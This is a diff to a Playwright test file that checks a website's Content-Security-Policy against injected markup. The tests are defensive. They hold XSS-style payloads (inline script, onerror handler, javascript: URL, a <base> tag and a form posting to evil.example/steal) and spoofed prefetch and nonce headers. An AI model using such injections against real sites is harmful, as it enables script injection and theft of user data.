@@ -43,6 +43,24 @@ async function violations(page: Page): Promise<unknown> {
   );
 }
 
+/**
+ * Adds `markup` to every HTML document the server returns, before `</body>`.
+ * The realistic attack is HTML that reaches the document unescaped; a script
+ * created from the test through the automation protocol would inherit trust
+ * under `strict-dynamic` and prove nothing.
+ */
+async function injectIntoDocuments(page: Page, markup: string): Promise<void> {
+  await page.route('**/*', async (route) => {
+    if (route.request().resourceType() !== 'document') {
+      await route.continue();
+      return;
+    }
+    const response = await route.fetch();
+    const html = (await response.text()).replace('</body>', `${markup}</body>`);
+    await route.fulfill({ response, body: html });
+  });
+}
+
 async function login(page: Page, returnTo: string): Promise<void> {
   await page.goto(`/admin/logga-in?returnTo=${encodeURIComponent(returnTo)}`);
   await page.getByLabel('E-post').fill(ADMIN_EMAIL);
@@ -125,23 +143,13 @@ test.describe('page Content-Security-Policy', () => {
     // `document.createElement` from the test: a script created by code the
     // browser already trusts (here, the automation protocol) inherits that
     // trust under `strict-dynamic` and proves nothing.
-    await page.route('**/*', async (route) => {
-      const request = route.request();
-      if (request.resourceType() !== 'document') {
-        await route.continue();
-        return;
-      }
-      const response = await route.fetch();
-      const html = (await response.text()).replace(
-        '</body>',
-        [
-          '<script>window.__injectedScript = true;</script>',
-          '<img src="x" onerror="window.__injectedHandler = true">',
-          '</body>',
-        ].join(''),
-      );
-      await route.fulfill({ response, body: html });
-    });
+    await injectIntoDocuments(
+      page,
+      [
+        '<script>window.__injectedScript = true;</script>',
+        '<img src="x" onerror="window.__injectedHandler = true">',
+      ].join(''),
+    );
 
     await recordViolations(page);
     await page.goto('/');
@@ -194,5 +202,214 @@ test.describe('page Content-Security-Policy', () => {
       await page.waitForLoadState('networkidle');
       expect(await violations(page), route).toEqual([]);
     }
+  });
+
+  test('a prefetch header does not get a document past the policy', async ({
+    request,
+  }) => {
+    // Header-based exclusions are chosen by the client. Before the review
+    // that added this test, `Purpose: prefetch` returned a full HTML document
+    // with no policy, and `next-router-prefetch` let the client pick the
+    // nonce Next stamped onto its scripts.
+    for (const [key, value] of [
+      ['purpose', 'prefetch'],
+      ['sec-purpose', 'prefetch'],
+      ['next-router-prefetch', '1'],
+    ] as const) {
+      const response = await request.get('/', {
+        headers: { [key]: value, 'x-nonce': 'ATTACKER' },
+      });
+      expect(response.headers()['content-security-policy'], key).toContain(
+        "'nonce-",
+      );
+      expect(await response.text(), key).not.toContain('ATTACKER');
+    }
+  });
+
+  test('an unknown service is a real 404 that still carries the policy', async ({
+    request,
+  }) => {
+    const response = await request.get('/tjanster/finns-inte');
+    expect(response.status()).toBe(404);
+    expect(response.headers()['content-security-policy']).toContain("'nonce-");
+  });
+});
+
+test.describe('injected markup the policy refuses', () => {
+  test('a javascript: URL does not run', async ({ page }) => {
+    await injectIntoDocuments(
+      page,
+      '<a id="injected-js" href="javascript:window.__injectedUrl=true" style="position:fixed;top:0;left:0;z-index:99999;display:block;width:50px;height:50px">x</a>',
+    );
+    await recordViolations(page);
+    await page.goto('/');
+    await page.locator('#injected-js').click();
+    await expect
+      .poll(async () => JSON.stringify(await violations(page)))
+      .toContain('script-src');
+    expect(
+      await page.evaluate(() => Reflect.get(window, '__injectedUrl') === true),
+    ).toBe(false);
+  });
+
+  test('a <base> element cannot redirect relative URLs', async ({ page }) => {
+    await injectIntoDocuments(page, '<base href="https://evil.example/">');
+    await recordViolations(page);
+    await page.goto('/');
+    expect(await page.evaluate(() => document.baseURI)).not.toContain(
+      'evil.example',
+    );
+    expect(JSON.stringify(await violations(page))).toContain('base-uri');
+  });
+
+  test('external frames, objects, stylesheets and style elements are refused', async ({
+    page,
+  }) => {
+    await injectIntoDocuments(
+      page,
+      [
+        '<iframe src="https://example.com/"></iframe>',
+        '<object data="https://example.com/x.swf"></object>',
+        '<link rel="stylesheet" href="https://example.com/x.css">',
+        '<style>body{outline:7px solid rgb(1, 2, 3)}</style>',
+      ].join(''),
+    );
+    await recordViolations(page);
+    const response = await page.goto('/');
+    await page.waitForLoadState('networkidle');
+    const reported = JSON.stringify(await violations(page));
+    expect(reported).toContain('frame-src');
+    expect(reported).toContain('object-src');
+    expect(reported).toContain('style-src');
+
+    // The development policy allows inline style elements on purpose (the
+    // dev CSS pipeline injects them); only a production policy refuses one.
+    const policy = response?.headers()['content-security-policy'] ?? '';
+    if (!/style-src[^;]*'unsafe-inline'/.test(policy)) {
+      expect(
+        await page.evaluate(() => getComputedStyle(document.body).outlineColor),
+      ).not.toBe('rgb(1, 2, 3)');
+    }
+  });
+
+  test('a form cannot post off-site', async ({ page }) => {
+    await injectIntoDocuments(
+      page,
+      '<form id="injected-form" action="https://evil.example/steal" method="post"><input name="a" value="b"></form>',
+    );
+    await recordViolations(page);
+    await page.goto('/');
+    await page.evaluate(() => {
+      const form = document.getElementById('injected-form');
+      if (form instanceof HTMLFormElement) {
+        form.submit();
+      }
+    });
+    await expect
+      .poll(async () => JSON.stringify(await violations(page)))
+      .toContain('form-action');
+    expect(new URL(page.url()).host).not.toBe('evil.example');
+  });
+
+  test('a data: image is still allowed', async ({ page }) => {
+    await page.goto('/');
+    const loaded = await page.evaluate(
+      () =>
+        new Promise<boolean>((resolve) => {
+          const image = new Image();
+          image.onload = () => {
+            resolve(true);
+          };
+          image.onerror = () => {
+            resolve(false);
+          };
+          image.src =
+            'data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mNkYAAAAAYAAjCB0C8AAAAASUVORK5CYII=';
+        }),
+    );
+    expect(loaded).toBe(true);
+  });
+});
+
+test.describe('client-side navigation under the policy', () => {
+  // `page.goto` loads a fresh document every time. These follow links, so
+  // every page after the first arrives as an RSC payload into the document
+  // (and the nonce) the first one set up.
+  test('the public menu, back and forward raise no violation', async ({
+    page,
+  }) => {
+    await page.setViewportSize({ width: 1400, height: 900 });
+    await recordViolations(page);
+    await page.goto('/');
+    const menu = page.getByRole('navigation', { name: 'Huvudmeny' });
+    const hrefs = await menu
+      .getByRole('link')
+      .evaluateAll((links) => links.map((link) => link.getAttribute('href')));
+    expect(hrefs.length).toBeGreaterThan(2);
+    for (const href of hrefs) {
+      if (href === null) {
+        continue;
+      }
+      await menu.locator(`a[href="${href}"]`).click();
+      await expect(page).toHaveURL((url) => url.pathname === href);
+      await page.waitForLoadState('networkidle');
+    }
+    await page.goBack();
+    await page.goBack();
+    await page.goForward();
+    await page.waitForLoadState('networkidle');
+    expect(await violations(page)).toEqual([]);
+  });
+
+  test('the admin rail, a toast, a dialog and a sheet raise no violation', async ({
+    page,
+  }) => {
+    await page.setViewportSize({ width: 1400, height: 900 });
+    await recordViolations(page);
+    await login(page, '/admin');
+    const rail = page.getByRole('navigation', { name: 'Admin' }).first();
+    const hrefs = await rail
+      .getByRole('link')
+      .evaluateAll((links) => links.map((link) => link.getAttribute('href')));
+    for (const href of hrefs) {
+      if (href === null) {
+        continue;
+      }
+      await rail.locator(`a[href="${href}"]`).first().click();
+      await expect(page).toHaveURL((url) => url.pathname === href);
+      await page.waitForLoadState('networkidle');
+    }
+
+    await page.goto('/admin/styleguide');
+    await page.getByRole('button', { name: 'Fel (stannar kvar)' }).click();
+    await expect(
+      page.getByText('Arbetsordern har ändrats av någon annan.'),
+    ).toBeVisible();
+    // Sonner's stylesheet is allowed by hash; if the hash went stale the toast
+    // would render unstyled, in the document flow instead of fixed.
+    expect(
+      await page
+        .locator('[data-sonner-toaster]')
+        .first()
+        .evaluate((toaster) => getComputedStyle(toaster).position),
+    ).toBe('fixed');
+
+    await page
+      .getByRole('button', { name: 'Ta bort arbetsorder', exact: true })
+      .first()
+      .click();
+    await expect(page.getByRole('dialog')).toBeVisible();
+    await page.keyboard.press('Escape');
+    await page.getByRole('button', { name: 'Öppna panel' }).click();
+    await expect(page.getByRole('dialog')).toBeVisible();
+    await page.keyboard.press('Escape');
+
+    // Radix `Select.Viewport` renders its own `<style>`, which needs the
+    // nonce passed in (lib/security/nonce.ts). Opening one is what checks it:
+    // a closed select renders nothing.
+    await page.locator('#sg-select').click();
+    await expect(page.getByRole('listbox')).toBeVisible();
+    await page.keyboard.press('Escape');
+    expect(await violations(page)).toEqual([]);
   });
 });
